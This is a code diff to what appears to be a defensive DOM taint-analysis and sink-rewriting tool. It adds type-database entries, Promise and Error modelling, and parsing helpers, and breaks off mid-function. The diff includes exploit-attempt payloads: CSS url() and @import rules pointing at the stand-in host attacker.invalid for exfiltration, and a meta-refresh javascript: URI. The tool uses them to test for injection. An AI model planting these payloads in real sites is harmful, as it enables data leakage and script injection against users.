@@ -723,17 +723,23 @@ const DEFAULT_TYPE_DB = {
         body:        { readType: 'HTMLElement', domIdentity: 'singleton' },
         documentElement: { readType: 'HTMLElement', domIdentity: 'singleton' },
         head:        { readType: 'HTMLElement', domIdentity: 'singleton' },
+        activeElement: { readType: 'HTMLElement' },
+        currentScript: { readType: 'HTMLScriptElement' },
         implementation: { readType: 'DOMImplementation' },
       },
       methods: {
         createElement: {
           returnType: { fromArg: 0, map: {}, default: 'HTMLElement' },
         },
+        createElementNS: {
+          returnType: { fromArg: 1, map: {}, default: 'HTMLElement' },
+        },
         createTextNode:    { returnType: 'Node' },
         createDocumentFragment: { returnType: 'DocumentFragment' },
         createRange:       { returnType: 'Range' },
         getElementById:    { returnType: 'HTMLElement', domIdentity: 'arg:0' },
         getElementsByTagName: { returnType: 'HTMLCollection' },
+        getElementsByTagNameNS: { returnType: 'HTMLCollection' },
         getElementsByClassName: { returnType: 'HTMLCollection' },
         querySelector:     { returnType: 'HTMLElement', domIdentity: 'arg:0' },
         querySelectorAll:  { returnType: 'NodeList' },
@@ -818,7 +824,7 @@ const DEFAULT_TYPE_DB = {
           args: [{ sink: 'code', severity: 'high', exploit: 'js-expression' }],
           restSink: { sink: 'code', severity: 'high', exploit: 'js-expression' },
         },
-        open: { args: [{ sink: 'navigation', severity: 'medium', exploit: 'url-javascript-scheme' }] },
+        open: { args: [{ sink: 'navigation', severity: 'medium', exploit: 'url-javascript-scheme' }], returnType: 'Window' },
         postMessage: {},
         importScripts: {
           args: [{ sink: 'url', severity: 'high', exploit: 'url-script' }],
@@ -846,7 +852,10 @@ const DEFAULT_TYPE_DB = {
         // HTMLStyleElement) override with stronger sinks. Carrying
         // sink:'text' here means unknown-tag writes resolve to the
         // safe baseline rather than scanning every subtype.
-        textContent: { sink: 'text', severity: 'safe' },
+        textContent:   { sink: 'text', severity: 'safe' },
+        ownerDocument: { readType: 'Document' },
+        parentElement: { readType: 'HTMLElement' },
+        parentNode:    { readType: 'Node' },
       },
       methods: {
         appendChild:  { args: [{}] },
@@ -862,6 +871,7 @@ const DEFAULT_TYPE_DB = {
       extends: 'DocumentFragment',
       props: {
         innerHTML: { sink: 'html', exploit: 'html-innerHTML' },
+        host:      { readType: 'HTMLElement' },
       },
       methods: {
         setHTMLUnsafe:    { args: [{ sink: 'html', exploit: 'html-innerHTML' }] },
@@ -872,10 +882,10 @@ const DEFAULT_TYPE_DB = {
     },
     CSSStyleDeclaration: {
       props: {
-        cssText: { sink: 'css', severity: 'medium' },
+        cssText: { sink: 'css', severity: 'medium', exploit: 'css-injection' },
       },
       methods: {
-        setProperty: { args: [{}, { sink: 'css', severity: 'low' }] },
+        setProperty: { args: [{}, { sink: 'css', severity: 'low', exploit: 'css-injection' }] },
       },
     },
     Element: {
@@ -895,6 +905,10 @@ const DEFAULT_TYPE_DB = {
         dataset:    { readType: 'DOMStringMap', domIdentity: 'derived' },
         shadowRoot: { readType: 'ShadowRoot' },
         style:      { readType: 'CSSStyleDeclaration' },
+        firstElementChild:      { readType: 'HTMLElement' },
+        lastElementChild:       { readType: 'HTMLElement' },
+        nextElementSibling:     { readType: 'HTMLElement' },
+        previousElementSibling: { readType: 'HTMLElement' },
       },
       methods: {
         insertAdjacentHTML: { args: [{}, { sink: 'html', exploit: 'html-innerHTML' }] },
@@ -930,6 +944,7 @@ const DEFAULT_TYPE_DB = {
         querySelector:     { returnType: 'HTMLElement', domIdentity: 'arg:0' },
         querySelectorAll:  { returnType: 'NodeList' },
         getElementsByTagName:   { returnType: 'HTMLCollection' },
+        getElementsByTagNameNS: { returnType: 'HTMLCollection' },
         getElementsByClassName: { returnType: 'HTMLCollection' },
         closest:           { returnType: 'HTMLElement' },
         matches:           { args: [{}] },
@@ -945,8 +960,10 @@ const DEFAULT_TYPE_DB = {
     HTMLIFrameElement: {
       extends: 'HTMLElement',
       props: {
-        src:    { sink: 'url',  exploit: 'url-javascript-scheme' },
-        srcdoc: { sink: 'html', exploit: 'html-document-write'   },
+        src:             { sink: 'url',  exploit: 'url-javascript-scheme' },
+        srcdoc:          { sink: 'html', exploit: 'html-document-write'   },
+        contentWindow:   { readType: 'Window' },
+        contentDocument: { readType: 'Document' },
       },
     },
     HTMLScriptElement: {
@@ -964,11 +981,19 @@ const DEFAULT_TYPE_DB = {
     },
     HTMLObjectElement: {
       extends: 'HTMLElement',
-      props: { data: { sink: 'url', exploit: 'url-javascript-scheme' } },
+      props: {
+        data:            { sink: 'url', exploit: 'url-javascript-scheme' },
+        contentWindow:   { readType: 'Window' },
+        contentDocument: { readType: 'Document' },
+      },
     },
     HTMLFrameElement: {
       extends: 'HTMLElement',
-      props: { src: { sink: 'url', exploit: 'url-javascript-scheme' } },
+      props: {
+        src:             { sink: 'url', exploit: 'url-javascript-scheme' },
+        contentWindow:   { readType: 'Window' },
+        contentDocument: { readType: 'Document' },
+      },
     },
     HTMLAnchorElement: {
       extends: 'HTMLElement',
@@ -989,6 +1014,10 @@ const DEFAULT_TYPE_DB = {
       extends: 'HTMLElement',
       props: { href: { sink: 'url', exploit: 'url-javascript-scheme' } },
     },
+    HTMLMetaElement: {
+      extends: 'HTMLElement',
+      props: { content: { sink: 'url', severity: 'medium', exploit: 'meta-refresh' } },
+    },
     HTMLFormElement: {
       extends: 'HTMLElement',
       props: { action: { sink: 'url', exploit: 'url-javascript-scheme' } },
@@ -1004,8 +1033,8 @@ const DEFAULT_TYPE_DB = {
     HTMLStyleElement: {
       extends: 'HTMLElement',
       props: {
-        textContent: { sink: 'css' },
-        innerText:   { sink: 'css' },
+        textContent: { sink: 'css', exploit: 'css-injection' },
+        innerText:   { sink: 'css', exploit: 'css-injection' },
       },
     },
     HTMLImageElement: { extends: 'HTMLElement' },
@@ -1513,6 +1542,7 @@ const DEFAULT_TYPE_DB = {
     area:   'HTMLAreaElement',
     base:   'HTMLBaseElement',
     link:   'HTMLLinkElement',
+    meta:   'HTMLMetaElement',
     form:   'HTMLFormElement',
     input:  'HTMLInputElement',
     button: 'HTMLButtonElement',
@@ -1632,17 +1662,34 @@ const DEFAULT_TYPE_DB = {
         { name: 'embedded-semi', trigger: 'contains', payload: ';alert(1);' },
       ],
     },
+    // CSS injection (`style.textContent`, `el.style.cssText`,
+    // `el.style.setProperty`): exfiltration / UI redressing via
+    // injected url() rule.
+    'css-injection': {
+      attempts: [
+        { name: 'css-url-exfil', trigger: 'contains', payload: 'body{background:url(https://attacker.invalid/leak)}' },
+        { name: 'css-import',    trigger: 'contains', payload: '@import url(https://attacker.invalid/x.css);' },
+      ],
+    },
+    // `<meta http-equiv="refresh" content="...">` redirect / script URI.
+    'meta-refresh': {
+      attempts: [
+        { name: 'meta-refresh-url', trigger: 'contains', payload: '0;url=javascript:alert(1)' },
+      ],
+    },
   },
 };
 
-// Wire createElement's dynamic return-type map from tagMap so
-// the two stay in sync. Kept here (not inline in the Document
-// descriptor above) so tagMap remains the single source of
+// Wire createElement / createElementNS dynamic return-type maps
+// from tagMap so they stay in sync. Kept here (not inline in the
+// Document descriptor above) so tagMap remains the single source of
 // truth.
 (function () {
   var map = DEFAULT_TYPE_DB.types.Document.methods.createElement.returnType.map;
+  var nsMap = DEFAULT_TYPE_DB.types.Document.methods.createElementNS.returnType.map;
   for (var tag in DEFAULT_TYPE_DB.tagMap) {
     map[tag] = DEFAULT_TYPE_DB.tagMap[tag];
+    nsMap[tag] = DEFAULT_TYPE_DB.tagMap[tag];
   }
   // Wire Element.setAttribute's sinkIfArgEquals.values to
   // db.attrSinks so attribute classification has exactly one
@@ -18660,9 +18707,18 @@ function mergeLabelSets(a, b) {
 function unwrapPromiseVariant(v) {
   let cur = v;
   const seen = new Set();
-  while (cur && cur.resolutionValue && !seen.has(cur)) {
-    seen.add(cur);
-    cur = cur.resolutionValue;
+  while (cur && !seen.has(cur)) {
+    if (cur.resolutionValue) {
+      seen.add(cur);
+      cur = cur.resolutionValue;
+      continue;
+    }
+    if (cur._promiseBox && cur._promiseBox.value) {
+      seen.add(cur);
+      cur = cur._promiseBox.value;
+      continue;
+    }
+    break;
   }
   return cur;
 }
@@ -18679,6 +18735,67 @@ function unwrapPromiseValue(val) {
     return changed ? D.disjunct(out, val.provenance) : val;
   }
   return unwrapPromiseVariant(val);
+}
+
+const ERROR_CTORS = new Set([
+  'Error', 'TypeError', 'RangeError', 'SyntaxError',
+  'ReferenceError', 'URIError', 'EvalError', 'AggregateError',
+]);
+
+function buildErrorObject(ctx, state, instr, ctorName, args, loc) {
+  const isAgg = ctorName === 'AggregateError';
+  const errorsArg = isAgg ? args[0] : null;
+  const msgArg = isAgg ? args[1] : args[0];
+  const optArg = isAgg ? args[2] : args[1];
+
+  const fields = Object.create(null);
+  fields.name = D.concrete(ctorName, 'string', loc);
+  if (msgArg && msgArg.kind !== D.V.BOTTOM &&
+      !(msgArg.kind === D.V.CONCRETE && msgArg.value === undefined)) {
+    if (msgArg.kind === D.V.CONCRETE) {
+      let mv = D.concrete(String(msgArg.value), 'string', loc, msgArg.labels);
+      if (msgArg.assumptionIds) mv = D.withAssumptionIds(mv, msgArg.assumptionIds);
+      if (msgArg.sanitizedFor) mv = D.withSanitizedFor(mv, msgArg.sanitizedFor);
+      if (msgArg.formula) mv = D.withFormula(mv, msgArg.formula);
+      fields.message = mv;
+    } else {
+      fields.message = msgArg;
+    }
+  } else {
+    fields.message = D.concrete('', 'string', loc);
+  }
+  fields.stack = D.opaque([], 'String', loc);
+  if (isAgg && errorsArg) {
+    fields.errors = errorsArg;
+  }
+  if (optArg && optArg.kind !== D.V.BOTTOM) {
+    let causeVal = null;
+    for (const ov of D.disjunctVariants(unwrapPromiseValue(optArg))) {
+      if (ov && ov.kind === D.V.OBJECT && ov.objId) {
+        const oc = D.overlayGet(state.heap, ov.objId);
+        if (oc && oc.fields && oc.fields.cause !== undefined) {
+          causeVal = causeVal ? D.join(causeVal, oc.fields.cause) : oc.fields.cause;
+        }
+      }
+    }
+    if (causeVal) fields.cause = causeVal;
+  }
+
+  const objId = siteObjId(ctx, state, instr, 'err');
+  const cell = Object.freeze({
+    kind: 'Object',
+    fields: Object.freeze(fields),
+    typeName: ctorName,
+    origin: loc,
+  });
+  state = writeHeapCell(state, objId, cell);
+  let ref = D.objectRef(objId, ctorName, loc);
+  const reached = collectReachableHeapTaint(state, args);
+  if (reached.labels.size > 0) {
+    ref = D.withLabels(ref, reached.labels);
+    if (reached.chainIds.length > 0) ref = D.withAssumptionIds(ref, reached.chainIds);
+  }
+  return { state, value: ref };
 }
 
 // Collect taint labels and assumption chains reachable from a
@@ -21242,6 +21359,9 @@ async function applySetProp(ctx, state, instr) {
 // Otherwise emits a TaintFlow via emitTaintFlow.
 function maybeEmitSinkFlowForWrite(ctx, obj, propName, val, loc) {
   if (!ctx.typeDB || !obj || !obj.typeName) return;
+  if (val && (val._promiseBox || val.resolutionValue)) {
+    val = unwrapPromiseValue(val);
+  }
   if (!val || !val.labels || val.labels.size === 0) return;
   const sinkInfo = TDB.classifySinkByTypeViaDB(ctx.typeDB, obj.typeName, propName);
   if (!sinkInfo) return;
@@ -22832,18 +22952,25 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
   // --- 2. Promise.prototype.then / catch / finally value chaining ---
   if (PROMISE_METHODS.has(m) && tv.typeName === 'Promise') {
     const db = ctx.typeDB;
+    const box = tv._promiseBox || null;
+    const curRes = (box && box.value)
+      ? (tv.resolutionValue ? D.join(tv.resolutionValue, box.value) : box.value)
+      : tv.resolutionValue;
+    const curRej = (box && box.rejected)
+      ? (tv.rejectionValue ? D.join(tv.rejectionValue, box.rejected) : box.rejected)
+      : tv.rejectionValue;
     let resolvedParam = null;
-    if (tv.resolutionValue) {
-      resolvedParam = tv.resolutionValue;
+    if (curRes) {
+      resolvedParam = curRes;
     } else if (tv.innerType) {
       const validType = db && dbType(db, tv.innerType) ? tv.innerType : null;
       resolvedParam = D.opaque(tv.assumptionIds || [], validType, loc, tv.labels);
-    } else if (!tv.rejectionValue) {
+    } else if (!curRej) {
       resolvedParam = D.opaque(tv.assumptionIds || [], null, loc, tv.labels);
       if (tv.formula) resolvedParam = D.withFormula(resolvedParam, tv.formula);
       if (tv.sanitizedFor) resolvedParam = D.withSanitizedFor(resolvedParam, tv.sanitizedFor);
     }
-    const rejectedParam = tv.rejectionValue || D.opaque([], null, loc);
+    const rejectedParam = curRej || D.opaque([], null, loc);
     if (m === 'finally') {
       return { state, value: tv };
     }
@@ -22855,6 +22982,14 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
       if (!hasFulfillArg && !hasRejectArg) {
         return { state, value: tv };
       }
+      if (box) {
+        if (hasFulfillArg && !box.onFulfilled.some(w => w.cb === onFulfilled)) {
+          box.onFulfilled.push({ cb: onFulfilled, loc, instr });
+        }
+        if (hasRejectArg && !box.onRejected.some(w => w.cb === onRejected)) {
+          box.onRejected.push({ cb: onRejected, loc, instr });
+        }
+      }
       let outVal = null;
       if (hasFulfillArg && resolvedParam) {
         const hasUserCb = D.disjunctVariants(onFulfilled).some(v =>
@@ -22864,16 +22999,16 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
             ctx, state, instr, onFulfilled, D.concrete(undefined, undefined, loc),
             [resolvedParam], loc
           );
-          outVal = wrapPromiseValue(res.value, loc, !hasRejectArg ? tv.rejectionValue : null);
+          outVal = wrapPromiseValue(res.value, loc, !hasRejectArg ? curRej : null);
         } else {
           const reached = collectReachableHeapTaint(state, [resolvedParam, onFulfilled]);
           outVal = D.opaque(reached.chainIds, 'Promise', loc, reached.labels);
-          if (!hasRejectArg && tv.rejectionValue) {
-            outVal = Object.freeze(Object.assign({}, outVal, { rejectionValue: tv.rejectionValue }));
+          if (!hasRejectArg && curRej) {
+            outVal = Object.freeze(Object.assign({}, outVal, { rejectionValue: curRej }));
           }
         }
-      } else if (!hasFulfillArg && tv.resolutionValue) {
-        outVal = wrapPromiseValue(tv.resolutionValue, loc);
+      } else if (!hasFulfillArg && curRes) {
+        outVal = wrapPromiseValue(curRes, loc);
       }
       if (hasRejectArg) {
         const hasRejCb = D.disjunctVariants(onRejected).some(v =>
@@ -22885,7 +23020,7 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
           );
           const wrappedRj = wrapPromiseValue(rjRes.value, loc);
           outVal = outVal ? D.join(outVal, wrappedRj) : wrappedRj;
-        } else if (tv.rejectionValue) {
+        } else if (curRej) {
           const reached = collectReachableHeapTaint(state, [rejectedParam, onRejected]);
           const w = D.opaque(reached.chainIds, 'Promise', loc, reached.labels);
           outVal = outVal ? D.join(outVal, w) : w;
@@ -22895,6 +23030,10 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
     }
     if (m === 'catch') {
       const onRejected = effectiveArgs[0];
+      if (box && onRejected && !(onRejected.kind === D.V.CONCRETE && onRejected.value == null) &&
+          !box.onRejected.some(w => w.cb === onRejected)) {
+        box.onRejected.push({ cb: onRejected, loc, instr });
+      }
       const hasUserCb = onRejected && D.disjunctVariants(onRejected).some(v =>
         v && (v.kind === D.V.CLOSURE || v.boundCall || v.boundMethod));
       if (hasUserCb) {
@@ -22903,8 +23042,8 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
           [rejectedParam], loc
         );
         const caughtVal = wrapPromiseValue(res.value, loc);
-        if (tv.resolutionValue) {
-          return { state, value: D.join(wrapPromiseValue(tv.resolutionValue, loc), caughtVal) };
+        if (curRes) {
+          return { state, value: D.join(wrapPromiseValue(curRes, loc), caughtVal) };
         }
         return { state, value: caughtVal };
       }
@@ -22912,9 +23051,35 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
     }
   }
 
-  // --- 3. Array instance methods ---
+  // --- 3. Array / WeakRef / Error instance methods ---
   if (tv.kind === D.V.OBJECT && tv.objId) {
     const cell = D.overlayGet(state.heap, tv.objId);
+    if (cell && cell.kind === 'WeakRef' && m === 'deref') {
+      return {
+        state,
+        value: (cell.fields && cell.fields.__weakTarget__) || D.concrete(undefined, undefined, loc),
+      };
+    }
+    if (cell && tv.typeName && ERROR_CTORS.has(tv.typeName) && m === 'toString') {
+      const nameVal = (cell.fields && cell.fields.name) || D.concrete(tv.typeName, 'string', loc);
+      const msgVal = (cell.fields && cell.fields.message) || D.concrete('', 'string', loc);
+      const nameStr = (nameVal.kind === D.V.CONCRETE && typeof nameVal.value === 'string') ? nameVal.value : tv.typeName;
+      if (msgVal.kind === D.V.CONCRETE && typeof msgVal.value === 'string') {
+        const txt = msgVal.value ? (nameStr + ': ' + msgVal.value) : nameStr;
+        let out = D.concrete(txt, 'string', loc, msgVal.labels);
+        if (msgVal.assumptionIds) out = D.withAssumptionIds(out, msgVal.assumptionIds);
+        if (msgVal.sanitizedFor) out = D.withSanitizedFor(out, msgVal.sanitizedFor);
+        return { state, value: out };
+      }
+      let out = D.opaque(msgVal.assumptionIds || [], 'String', loc, msgVal.labels);
+      if (msgVal.sanitizedFor) out = D.withSanitizedFor(out, msgVal.sanitizedFor);
+      const msgF = formulaForValue(ctx, msgVal, loc);
+      if (msgF) {
+        const cf = SMT.mkConcat(SMT.mkConst(nameStr + ': '), msgF);
+        if (cf) out = D.withFormula(out, cf);
+      }
+      return { state, value: out };
+    }
     if (isArrayCell(tv, cell)) {
       const info = inspectArrayCell(cell);
       switch (m) {
@@ -24258,6 +24423,43 @@ async function applyBuiltinOnVariant(ctx, state, instr, tv, effectiveArgs, loc, 
         value: wrapPromiseValue(null, loc, effectiveArgs[0] || D.concrete(undefined, undefined, loc)),
       };
     }
+    if (m === 'withResolvers') {
+      if (!ctx._promiseResolveBoxes) ctx._promiseResolveBoxes = new Map();
+      const token = 'pwr_' + instr._id + '_' + ctx._promiseResolveBoxes.size;
+      const box = {
+        value: null,
+        rejected: null,
+        onFulfilled: [],
+        onRejected: [],
+        fired: new Set(),
+      };
+      ctx._promiseResolveBoxes.set(token, box);
+      const resolveFn = Object.freeze(Object.assign({},
+        D.opaque([], 'Function', loc),
+        { _promiseResolveToken: token }
+      ));
+      const rejectFn = Object.freeze(Object.assign({},
+        D.opaque([], 'Function', loc),
+        { _promiseRejectToken: token }
+      ));
+      const promVal = Object.freeze(Object.assign({},
+        D.opaque([], 'Promise', loc),
+        { _promiseBox: box }
+      ));
+      const resId = siteObjId(ctx, state, instr, 'pwr');
+      const resCell = Object.freeze({
+        kind: 'Object',
+        fields: Object.freeze({
+          promise: promVal,
+          resolve: resolveFn,
+          reject: rejectFn,
+        }),
+        typeName: null,
+        origin: loc,
+      });
+      state = writeHeapCell(state, resId, resCell);
+      return { state, value: D.objectRef(resId, null, loc) };
+    }
     if (m === 'all' || m === 'allSettled' || m === 'race' || m === 'any') {
       const iter = unwrapPromiseValue(effectiveArgs[0]);
       if (iter && iter.kind === D.V.OBJECT && iter.objId) {
@@ -24354,12 +24556,27 @@ async function applyCall(ctx, state, instr) {
     effectiveArgs = bound.args;
   }
 
-  // Synthetic `resolve(val)` / `reject(err)` tokens created by `new Promise(executor)`.
+  // Synthetic `resolve(val)` / `reject(err)` tokens created by
+  // `new Promise(executor)` or `Promise.withResolvers()`.
   if (callee && callee._promiseResolveToken && ctx._promiseResolveBoxes) {
     const box = ctx._promiseResolveBoxes.get(callee._promiseResolveToken);
     if (box) {
       const rv = effectiveArgs[0] || D.concrete(undefined, undefined, loc);
       box.value = box.value ? D.join(box.value, rv) : rv;
+      if (box.onFulfilled && box.onFulfilled.length > 0) {
+        const vfp = D.valueFingerprint(box.value);
+        for (let wi = 0; wi < box.onFulfilled.length; wi++) {
+          const w = box.onFulfilled[wi];
+          const fireKey = 'F:' + wi + ':' + vfp;
+          if (box.fired.has(fireKey)) continue;
+          box.fired.add(fireKey);
+          const r = await invokeCalleeValue(
+            ctx, state, w.instr || instr, w.cb,
+            D.concrete(undefined, undefined, w.loc || loc), [box.value], w.loc || loc
+          );
+          state = r.state;
+        }
+      }
     }
     return D.setReg(state, instr.dest, D.concrete(undefined, undefined, loc));
   }
@@ -24368,8 +24585,28 @@ async function applyCall(ctx, state, instr) {
     if (box) {
       const rj = effectiveArgs[0] || D.concrete(undefined, undefined, loc);
       box.rejected = box.rejected ? D.join(box.rejected, rj) : rj;
+      if (box.onRejected && box.onRejected.length > 0) {
+        const vfp = D.valueFingerprint(box.rejected);
+        for (let wi = 0; wi < box.onRejected.length; wi++) {
+          const w = box.onRejected[wi];
+          const fireKey = 'R:' + wi + ':' + vfp;
+          if (box.fired.has(fireKey)) continue;
+          box.fired.add(fireKey);
+          const r = await invokeCalleeValue(
+            ctx, state, w.instr || instr, w.cb,
+            D.concrete(undefined, undefined, w.loc || loc), [box.rejected], w.loc || loc
+          );
+          state = r.state;
+        }
+      }
     }
     return D.setReg(state, instr.dest, D.concrete(undefined, undefined, loc));
+  }
+
+  // Bare Error(...) / TypeError(...) / AggregateError(...) calls without `new`.
+  if (callee && callee.globalName && ERROR_CTORS.has(callee.globalName)) {
+    const errRes = buildErrorObject(ctx, state, instr, callee.globalName, effectiveArgs, loc);
+    return D.setReg(errRes.state, instr.dest, errRes.value);
   }
 
   // Wave 12b: record every call site on the trace. Consumers
@@ -25337,6 +25574,9 @@ function extractStringCandidates(val) {
 function maybeEmitSinkFlowForCall(ctx, instr, thisValue, argValues, loc, callee, isConstruct) {
   const db = ctx.typeDB;
   if (!db) return;
+  if (argValues && argValues.some(a => a && (a._promiseBox || a.resolutionValue))) {
+    argValues = argValues.map(a => (a && (a._promiseBox || a.resolutionValue)) ? unwrapPromiseValue(a) : a);
+  }
 
   const calleeVariants = callee ? D.disjunctVariants(callee) : [null];
   for (const cv of calleeVariants) {
@@ -25741,6 +25981,32 @@ async function applyNew(ctx, state, instr) {
       if (pTarget.assumptionIds) pRef = D.withAssumptionIds(pRef, pTarget.assumptionIds);
     }
     return D.setReg(state, instr.dest, pRef);
+  }
+
+  // Builtin `new Error(msg, { cause })` / `TypeError` / `AggregateError`.
+  if (ctorValue && ctorValue.globalName && ERROR_CTORS.has(ctorValue.globalName)) {
+    const errRes = buildErrorObject(ctx, state, instr, ctorValue.globalName, effectiveArgs, loc);
+    return D.setReg(errRes.state, instr.dest, errRes.value);
+  }
+
+  // Builtin `new WeakRef(target)` — live cell exposing `deref() -> target`.
+  if (ctorValue && ctorValue.globalName === 'WeakRef') {
+    const target = unwrapPromiseValue(effectiveArgs[0]) || D.concrete(undefined, undefined, loc);
+    const refId = siteObjId(ctx, state, instr, 'wref');
+    const wCell = Object.freeze({
+      kind: 'WeakRef',
+      fields: Object.freeze({ __weakTarget__: target }),
+      typeName: 'WeakRef',
+      origin: loc,
+    });
+    state = writeHeapCell(state, refId, wCell);
+    let wRef = D.objectRef(refId, 'WeakRef', loc);
+    const reached = collectReachableHeapTaint(state, [target]);
+    if (reached.labels.size > 0) {
+      wRef = D.withLabels(wRef, reached.labels);
+      if (reached.chainIds.length > 0) wRef = D.withAssumptionIds(wRef, reached.chainIds);
+    }
+    return D.setReg(state, instr.dest, wRef);
   }
 
   // Class objects: when a class is lowered via ClassDeclaration,
@@ -29329,6 +29595,98 @@ function splitTopLevelCallArgs(argText) {
   return args;
 }
 
+// Split a top-level simple assignment (`lhs = rhs;`) without being fooled by
+// parentheses inside the LHS (e.g. `document.querySelector("a").href = x`),
+// comparisons (`==`, `===`, `!=`, `<=`, `>=`), or arrow functions (`=>`).
+function splitTopLevelAssign(stmtText) {
+  const s = stmtText.replace(/;\s*$/, '').trim();
+  let depth = 0;
+  let quote = null;
+  for (let i = 0; i < s.length; i++) {
+    const ch = s[i];
+    if (quote) {
+      if (ch === '\\') { i++; continue; }
+      if (ch === quote) quote = null;
+      continue;
+    }
+    if (ch === '"' || ch === "'" || ch === '`') { quote = ch; continue; }
+    if (ch === '/' && s[i + 1] === '/') {
+      const nl = s.indexOf('\n', i + 2);
+      i = nl < 0 ? s.length : nl;
+      continue;
+    }
+    if (ch === '/' && s[i + 1] === '*') {
+      const end = s.indexOf('*/', i + 2);
+      i = end < 0 ? s.length : end + 1;
+      continue;
+    }
+    if (ch === '(' || ch === '[' || ch === '{') { depth++; continue; }
+    if (ch === ')' || ch === ']' || ch === '}') { if (depth > 0) depth--; continue; }
+    if (ch === '=' && depth === 0) {
+      const prev = i > 0 ? s[i - 1] : '';
+      const next = i + 1 < s.length ? s[i + 1] : '';
+      if (next === '=' || next === '>' || prev === '!' || prev === '=' || prev === '<' || prev === '>') {
+        continue;
+      }
+      // Skip compound assignment operators (+=, -=, etc.)
+      if (/[+\-*/%&|^~?]/.test(prev)) continue;
+      const target = s.slice(0, i).trim();
+      const rhs = s.slice(i + 1).trim();
+      if (target && rhs) return { target, rhs };
+      return null;
+    }
+  }
+  return null;
+}
+
+// Split a top-level call expression (`callee(args);`) by matching the opening
+// `(` that pairs with the trailing `)`, so `a(b).c(d)` splits at `.c(` rather
+// than `a(`.
+function splitTopLevelCall(stmtText) {
+  const s = stmtText.replace(/;\s*$/, '').trim();
+  if (!s.endsWith(')')) return null;
+  // Walk forward tracking paren pairs at depth 0 -> 1 so we find the opening
+  // `(` that matches the very last `)`.
+  let depth = 0;
+  let quote = null;
+  let openForFinal = -1;
+  for (let i = 0; i < s.length; i++) {
+    const ch = s[i];
+    if (quote) {
+      if (ch === '\\') { i++; continue; }
+      if (ch === quote) quote = null;
+      continue;
+    }
+    if (ch === '"' || ch === "'" || ch === '`') { quote = ch; continue; }
+    if (ch === '/' && s[i + 1] === '/') {
+      const nl = s.indexOf('\n', i + 2);
+      i = nl < 0 ? s.length : nl;
+      continue;
+    }
+    if (ch === '/' && s[i + 1] === '*') {
+      const end = s.indexOf('*/', i + 2);
+      i = end < 0 ? s.length : end + 1;
+      continue;
+    }
+    if (ch === '(') {
+      if (depth === 0) openForFinal = i;
+      depth++;
+    } else if (ch === ')') {
+      depth--;
+      if (depth === 0 && i !== s.length - 1) openForFinal = -1;
+    } else if (ch === '[' || ch === '{') {
+      depth++;
+    } else if (ch === ']' || ch === '}') {
+      if (depth > 0) depth--;
+    }
+  }
+  if (openForFinal <= 0 || depth !== 0) return null;
+  const calleeText = s.slice(0, openForFinal).trim();
+  const argText = s.slice(openForFinal + 1, -1);
+  if (!calleeText) return null;
+  return { calleeText, argText, args: splitTopLevelCallArgs(argText) };
+}
+
 // --- CSS declaration parser ---------------------------------------------
 //
 // Port of the legacy `parseStyleDecls`. Splits a style
@@ -30325,7 +30683,7 @@ function convertJsFile(jsSource, trace, filename) {
     if (rewrite) replacements.push(rewrite);
   }
 
-  // --- 2. Tainted navigation / URL / setAttribute sinks → __safeNav / block -
+  // --- 2. Tainted navigation / URL / setAttribute / srcdoc / script sinks -
   const handledSinkSpans = new Set();
   for (const flow of trace.taintFlows || []) {
     if (!matchesFile(flow.sink && flow.sink.location)) continue;
@@ -30336,55 +30694,78 @@ function convertJsFile(jsSource, trace, filename) {
     const sinkKind = flow.sink.kind;
     const sinkProp = flow.sink.prop || '';
     const isSetAttrSink = sinkProp === 'setAttribute' || sinkProp.startsWith('setAttribute(');
+    const isSetAttrNSSink = sinkProp === 'setAttributeNS' || sinkProp.startsWith('setAttributeNS(');
+    const isAnySetAttr = isSetAttrSink || isSetAttrNSSink;
     const isNav = sinkKind === 'navigation' ||
       (sinkKind === 'url' && (
         sinkProp === 'src' || sinkProp === 'href' ||
         sinkProp === 'action' || sinkProp === 'formaction' ||
-        sinkProp === 'data' || isSetAttrSink
+        sinkProp === 'formAction' || sinkProp === 'data' || isAnySetAttr
       ));
-    const isEventSetAttr = sinkKind === 'code' && isSetAttrSink;
-    if (!isNav && !isEventSetAttr) continue;
+    const isEventSetAttr = sinkKind === 'code' && isAnySetAttr;
+    const isTaintedSrcdoc = sinkKind === 'html' && sinkProp === 'srcdoc';
+    const isTaintedScriptBody = sinkKind === 'code' &&
+      (sinkProp === 'textContent' || sinkProp === 'text' || sinkProp === 'innerText');
+    if (!isNav && !isEventSetAttr && !isTaintedSrcdoc && !isTaintedScriptBody) continue;
 
     const stmtText = sliceStatement(jsSource, flow.sink.location);
     if (!stmtText) continue;
 
-    // Case 2a: `el.setAttribute(attr, val)`
-    const setAttrMatch = stmtText.match(/^([\s\S]+?)\.setAttribute\s*\(([\s\S]*)\)\s*;?$/);
-    if (setAttrMatch) {
-      const recv = setAttrMatch[1].trim();
-      const args = splitTopLevelCallArgs(setAttrMatch[2]);
-      if (args.length >= 2) {
-        if (isEventSetAttr) {
+    const parsedAssign = splitTopLevelAssign(stmtText);
+    const parsedCall = !parsedAssign ? splitTopLevelCall(stmtText) : null;
+
+    // Case 2a-block: tainted `iframe.srcdoc = expr` or `script.textContent = expr`.
+    if ((isTaintedSrcdoc || isTaintedScriptBody) && parsedAssign) {
+      handledSinkSpans.add(spanKey);
+      replacements.push({
+        start: flow.sink.location.pos,
+        end: flow.sink.location.endPos,
+        replacement: isTaintedSrcdoc
+          ? '/* [blocked: unsafe dynamic srcdoc] */ void 0'
+          : '/* [blocked: unsafe dynamic script body] */ void 0',
+      });
+      continue;
+    }
+
+    // Case 2a: `el.setAttribute(attr, val)` / `el.setAttributeNS(ns, attr, val)`
+    if (parsedCall && /\.(setAttribute|setAttributeNS)$/.test(parsedCall.calleeText)) {
+      const mSet = parsedCall.calleeText.match(/^([\s\S]+?)\.(setAttribute|setAttributeNS)$/);
+      if (mSet) {
+        const recv = mSet[1].trim();
+        const method = mSet[2];
+        const isNS = method === 'setAttributeNS';
+        const args = parsedCall.args;
+        const valIdx = isNS ? 2 : 1;
+        if (args.length > valIdx) {
+          if (isEventSetAttr) {
+            handledSinkSpans.add(spanKey);
+            replacements.push({
